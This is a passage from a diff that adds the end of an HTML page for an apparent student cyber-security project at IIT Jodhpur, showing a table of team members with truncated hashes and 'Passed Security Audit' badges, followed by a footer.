+                  <td><code>sha256:d8c9...67ff</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+                <tr>
+                  <td>G25AIT2002 (Aalekh)</td>
+                  <td><code>sha256:7e2f...ab9e</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+                <tr>
+                  <td>G25AIT2065 (Md Umar)</td>
+                  <td><code>sha256:2b7c...9a0c</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+                <tr>
+                  <td>G25AIT2016 (Anu)</td>
+                  <td><code>sha256:0a12...8eef</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+                <tr>
+                  <td>G25AIT2124 (Vikrant)</td>
+                  <td><code>sha256:c3d4...5e6f</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+              </tbody>
+            </table>
+
+            <div class="academic-footer-seal mt-30">
+              <div class="seal-icon"><i class="fa-solid fa-graduation-cap"></i></div>
+              <p>Verified Academic Project &bull; Project Team #13 &bull; IIT Jodhpur Cyber Security Division</p>
+            </div>
+          </div>
+
+        </article>
+
+      </div>
+    </section>
+
+  </main>
+
+  <footer class="app-footer no-print">
+    <p>Project Team #13 - IIT Jodhpur Cyber Security Laboratory &copy; 2026. Made with ❤️ using native web standards.</p>
+  </footer>
+
+  <script src="app.js"></script>
+</body>
+</html>
